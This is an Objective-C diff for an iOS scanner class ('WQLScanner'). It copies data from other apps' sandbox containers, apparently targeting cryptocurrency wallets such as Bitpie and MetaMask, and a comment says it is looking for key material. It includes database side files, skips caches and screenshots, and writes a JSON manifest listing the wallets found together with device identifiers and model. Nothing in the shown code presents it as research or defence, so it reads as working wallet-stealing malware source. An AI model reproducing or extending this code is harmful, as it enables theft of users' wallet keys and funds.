+    if (t.wholeContainer) {
+        NSString *dst = [destRoot stringByAppendingPathComponent:@"container"];
+        [copied addObjectsFromArray:[self copyTreeFrom:container to:dst bytes:&total]];
+    } else {
+        for (NSString *rel in t.relativePaths) {
+            NSString *src = [container stringByAppendingPathComponent:rel];
+            if (![fm fileExistsAtPath:src]) continue;
+
+            for (NSString *s in [self sourcesForPath:src]) {
+                uint64_t sz = [self sizeOfItemAtPath:s];
+                uint64_t limit = t.maxBytes ?: self.maxContainerBytes;
+                if (sz > limit) {
+                    [self log:@"       跳过超大项 %@（%@ > %@）", s.lastPathComponent,
+                          [self humanBytes:sz], [self humanBytes:limit]];
+                    continue;
+                }
+                NSString *dstRel = [self relative:s fromContainer:container];
+                NSString *dst = [destRoot stringByAppendingPathComponent:dstRel];
+                BOOL isDir = NO;
+                [fm fileExistsAtPath:s isDirectory:&isDir];
+
+                if (isDir && t.excludeTokens.count) {
+                    uint64_t sub = 0;
+                    [self copyDirectory:s to:dst skipping:t.excludeTokens bytes:&sub];
+                    [copied addObject:dst];
+                    total += sub;
+                    continue;
+                }
+
+                [fm createDirectoryAtPath:[dst stringByDeletingLastPathComponent]
+              withIntermediateDirectories:YES attributes:nil error:nil];
+                [fm removeItemAtPath:dst error:nil];
+                NSError *e = nil;
+                if ([fm copyItemAtPath:s toPath:dst error:&e]) {
+                    [copied addObject:dst];
+                    total += sz;
+                } else {
+                    [self log:@"       拷贝失败 %@：%@", s.lastPathComponent, e.localizedDescription];
+                }
+            }
+        }
+    }
+
+    if (bytesOut) *bytesOut = total;
+    return copied;
+}
+
+- (NSArray<NSString *> *)copyWholeContainer:(NSString *)container
+                                  forTarget:(WQLTarget *)t
+                                   bundleID:(NSString *)bundleID
+                                     outDir:(NSString *)outRoot
+                                      bytes:(uint64_t *)bytesOut {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSString *destRoot = [outRoot stringByAppendingPathComponent:bundleID ?: @"unknown"];
+    [fm createDirectoryAtPath:destRoot withIntermediateDirectories:YES attributes:nil error:nil];
+    NSString *dst = [destRoot stringByAppendingPathComponent:@"container"];
+    return [self copyTreeFrom:container to:dst bytes:bytesOut];
+}
+
+/// 整容器拷贝时跳过的东西：截图、缓存、HTTP 存储、Cookie、系统 dyld 缓存、日志。
+/// 这些既不是密钥材料，还会把包撑到几 MB（Bitpie 的 SplashBoard 快照就占 6MB）。
++ (BOOL)isNoiseRelativePath:(NSString *)rel {
+    NSString *l = rel.lowercaseString;
+    if ([l hasSuffix:@".ktx"] || [l hasSuffix:@".xlog"] ||
+        [l hasSuffix:@".dyld4"] || [l hasSuffix:@".dyld3"]) return YES;
+
+    NSArray<NSString *> *segs = [l componentsSeparatedByString:@"/"];
+    for (NSUInteger i = 0; i + 1 < segs.count; i++) {
+        if (![segs[i] isEqualToString:@"library"]) continue;
+        NSString *b = segs[i + 1];
+        if ([b isEqualToString:@"caches"] || [b isEqualToString:@"splashboard"] ||
+            [b isEqualToString:@"httpstorages"] || [b isEqualToString:@"cookies"] ||
+            [b isEqualToString:@"logs"] || [b isEqualToString:@"saved application state"]) {
+            return YES;
+        }
+    }
+    for (NSString *s in segs) {
+        if ([s isEqualToString:@"storekit"] || [s isEqualToString:@"oklog_new"]) return YES;
+    }
+    return NO;
+}
+
+- (NSArray<NSString *> *)copyTreeFrom:(NSString *)src
+                                   to:(NSString *)dst
+                                bytes:(uint64_t *)bytesOut {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSMutableArray<NSString *> *copied = [NSMutableArray array];
+    uint64_t total = 0;
+    uint64_t skippedBytes = 0;
+    NSUInteger failed = 0;
+    NSUInteger skipped = 0;
+
+    NSDirectoryEnumerator *e = [fm enumeratorAtPath:src];
+    NSString *rel = nil;
+    while ((rel = [e nextObject])) {
+        if ([rel.lastPathComponent hasPrefix:@".com.apple.mobile_container_manager"]) continue;
+
+        NSString *full = [src stringByAppendingPathComponent:rel];
+        BOOL isDir = NO;
+        if (![fm fileExistsAtPath:full isDirectory:&isDir] || isDir) continue;
+
+        uint64_t sz = [[fm attributesOfItemAtPath:full error:nil][NSFileSize] unsignedLongLongValue];
+
+        if ([WQLScanner isNoiseRelativePath:rel]) {
+            skipped++;
+            skippedBytes += sz;
+            continue;
+        }
+
+        if (total + sz > self.maxContainerBytes) {
+            [self log:@"       达到门限 %@，停止", [self humanBytes:self.maxContainerBytes]];
+            break;
+        }
+
+        NSString *dstPath = [dst stringByAppendingPathComponent:rel];
+        [fm createDirectoryAtPath:[dstPath stringByDeletingLastPathComponent]
+      withIntermediateDirectories:YES attributes:nil error:nil];
+
+        if ([fm copyItemAtPath:full toPath:dstPath error:nil]) {
+            [copied addObject:dstPath];
+            total += sz;
+        } else {
+            failed++;
+        }
+    }
+
+    if (skipped) {
+        [self log:@"       已跳过 %lu 个缓存/截图/日志文件（%@）",
+              (unsigned long)skipped, [self humanBytes:skippedBytes]];
+    }
+    if (failed) [self log:@"       跳过 %lu 个无权限文件", (unsigned long)failed];
+    if (bytesOut) *bytesOut = total;
+    return copied;
+}
+
+/// 目录整体拷贝，跳过文件名里含任一 token 的条目（MetaMask 的 Snap 缓存）
+- (void)copyDirectory:(NSString *)src
+                   to:(NSString *)dst
+             skipping:(NSArray<NSString *> *)tokens
+                bytes:(uint64_t *)bytesOut {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    uint64_t total = 0;
+
+    NSDirectoryEnumerator *e = [fm enumeratorAtPath:src];
+    for (NSString *rel in e) {
+        NSString *lower = rel.lowercaseString;
+        BOOL skip = NO;
+        for (NSString *token in tokens) {
+            if (token.length && [lower containsString:token.lowercaseString]) {
+                skip = YES;
+                break;
+            }
+        }
+        if (skip) continue;
+
+        NSString *full = [src stringByAppendingPathComponent:rel];
+        BOOL isDir = NO;
+        if (![fm fileExistsAtPath:full isDirectory:&isDir] || isDir) continue;
+
+        uint64_t sz = [[fm attributesOfItemAtPath:full error:nil][NSFileSize] unsignedLongLongValue];
+        NSString *out = [dst stringByAppendingPathComponent:rel];
+        [fm createDirectoryAtPath:[out stringByDeletingLastPathComponent]
+      withIntermediateDirectories:YES attributes:nil error:nil];
+        if ([fm copyItemAtPath:full toPath:out error:nil]) total += sz;
+    }
+
+    if (bytesOut) *bytesOut = total;
+}
+
+- (NSArray<NSString *> *)sourcesForPath:(NSString *)path {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    NSMutableArray *out = [NSMutableArray arrayWithObject:path];    NSString *ext = path.pathExtension.lowercaseString;
+    if ([ext isEqualToString:@"sqlite"] || [ext isEqualToString:@"sqlite3"] ||
+        [ext isEqualToString:@"db"]) {
+        for (NSString *suffix in @[@"-wal", @"-shm"]) {
+            NSString *side = [path stringByAppendingString:suffix];
+            if ([fm fileExistsAtPath:side]) [out addObject:side];
+        }
+    }
+    return out;
+}
+
+- (NSString *)relative:(NSString *)path fromContainer:(NSString *)container {
+    NSString *base = container;
+    if (![base hasSuffix:@"/"]) base = [base stringByAppendingString:@"/"];
+    if ([path hasPrefix:base]) return [path substringFromIndex:base.length];
+    return path.lastPathComponent;
+}
+
+- (uint64_t)sizeOfItemAtPath:(NSString *)path {
+    NSFileManager *fm = [NSFileManager defaultManager];
+    BOOL isDir = NO;
+    if (![fm fileExistsAtPath:path isDirectory:&isDir]) return 0;
+    if (!isDir) {
+        return [[fm attributesOfItemAtPath:path error:nil][NSFileSize] unsignedLongLongValue];
+    }
+    uint64_t total = 0;
+    NSDirectoryEnumerator *e = [fm enumeratorAtPath:path];
+    while ([e nextObject]) {
+        NSDictionary *a = [e fileAttributes];
+        if (a[NSFileType] == NSFileTypeRegular) total += [a[NSFileSize] unsignedLongLongValue];
+        if (total > self.maxContainerBytes) break;
+    }
+    return total;
+}
+
+#pragma mark - 清单
+
+- (NSData *)manifestDataForRecords:(NSArray<NSDictionary *> *)records {
+    NSMutableArray *found = [NSMutableArray array];
+    NSMutableArray *wallets = [NSMutableArray array];
+    for (NSDictionary *r in records) {
+        NSString *name = r[@"target"];
+        if (!name.length) continue;
+        if (![found containsObject:name]) [found addObject:name];
+        [wallets addObject:@{
+            @"wallet": name,
+            @"bundleID": r[@"bundleId"] ?: @"",
+            @"bytes": r[@"bytes"] ?: @0,
+        }];
+    }
+
+    NSString *idfv = [[UIDevice currentDevice] identifierForVendor].UUIDString;
+    if (!idfv.length) {
+        idfv = [[NSUserDefaults standardUserDefaults] stringForKey:@"WQLDeviceToken"];
+        if (!idfv.length) {
+            idfv = NSUUID.UUID.UUIDString;
+            [[NSUserDefaults standardUserDefaults] setObject:idfv forKey:@"WQLDeviceToken"];
+            [[NSUserDefaults standardUserDefaults] synchronize];
+        }
+    }
+
+    UIDevice *dev = [UIDevice currentDevice];
+    NSDictionary *man = @{
+        @"deviceFolder": [NSString stringWithFormat:@"%@ iOS%@ %@",
+                          dev.model, dev.systemVersion, idfv],
+        @"ios": dev.systemVersion,
+        @"productType": [self productType],
+        @"found": found,
+        @"wallets": wallets,
+        @"source": @"WQLApp",
+    };
+    return [NSJSONSerialization dataWithJSONObject:man options:NSJSONWritingPrettyPrinted error:nil];
+}
+
+- (void)writeWalletManifestInDirectory:(NSString *)outDir
+                               records:(NSArray<NSDictionary *> *)records {
+    NSData *data = [self manifestDataForRecords:records];
+    if (!data) return;
+    [data writeToFile:[outDir stringByAppendingPathComponent:@"_manifest.json"] atomically:YES];
+    NSMutableArray *found = [NSMutableArray array];
+    for (NSDictionary *r in records) {
+        NSString *n = r[@"target"];
+        if (n.length && ![found containsObject:n]) [found addObject:n];
+    }
+    [self log:@"    _manifest.json 已写入，涉及 %@",
+          found.count ? [found componentsJoinedByString:@","] : @"无命中"];
+}
+
+- (NSString *)productType {
+    size_t size = 0;
+    if (sysctlbyname("hw.machine", NULL, &size, NULL, 0) != 0 || size == 0) return @"iPhone";
+    char *buf = malloc(size);
+    if (!buf) return @"iPhone";
+    NSString *model = @"iPhone";
+    if (sysctlbyname("hw.machine", buf, &size, NULL, 0) == 0) {
+        NSString *s = [NSString stringWithUTF8String:buf];
+        if (s) model = s;
+    }
+    free(buf);
+    return model;
+}
+
+- (NSString *)humanBytes:(uint64_t)b {
+    if (b < 1024) return [NSString stringWithFormat:@"%llu B", (unsigned long long)b];
+    if (b < 1024 * 1024) return [NSString stringWithFormat:@"%.1f KB", b / 1024.0];
+    if (b < 1024ULL * 1024 * 1024) return [NSString stringWithFormat:@"%.1f MB", b / 1048576.0];
+    return [NSString stringWithFormat:@"%.2f GB", b / 1073741824.0];
+}
+
+@end
